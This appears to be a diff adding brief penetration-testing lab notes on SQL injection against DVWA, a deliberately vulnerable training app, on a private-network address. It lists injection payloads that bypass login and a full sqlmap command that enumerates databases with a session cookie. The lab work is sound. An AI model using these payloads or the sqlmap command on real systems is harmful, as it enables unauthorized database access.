@@ -1,0 +1,12 @@
+Target: http://192.168.56.101/dvwa/vulnerabilities/sqli/
+Parameter: id (GET) or 'id' in POST data
+
+Simple manual payloads tested:
+- ' OR '1'='1' -- 
+- ' OR 1=1 -- 
+Observed: login bypass / additional DB output when payload injected.
+
+Example sqlmap command used (lab only):
+sqlmap -u "http://192.168.56.101/dvwa/vulnerabilities/sqli/?id=1&Submit=Submit" --cookie="security=low; PHPSESSID=XXXX" --batch --dbs
+
+Saved outputs: exploits/sqlmap_output.txt (if dumped)
